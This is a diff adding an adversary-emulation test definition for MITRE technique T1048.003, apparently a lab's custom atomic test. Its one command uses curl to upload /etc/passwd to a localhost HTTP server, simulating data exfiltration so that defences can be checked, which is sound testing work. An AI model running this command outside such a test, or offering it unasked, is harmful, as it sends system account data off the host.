@@ -1,0 +1,10 @@
+attack_technique: T1048.003
+display_name: Exfiltration over plain HTTP (lab custom, localhost only)
+atomic_tests:
+- name: curl POST of /etc/passwd over plain HTTP
+  description: Uploads /etc/passwd to the lab's own HTTP server with curl --data-binary.
+  supported_platforms: [linux]
+  executor:
+    name: sh
+    command: |
+      curl -s -X POST --data-binary @/etc/passwd http://127.0.0.1:8765/upload
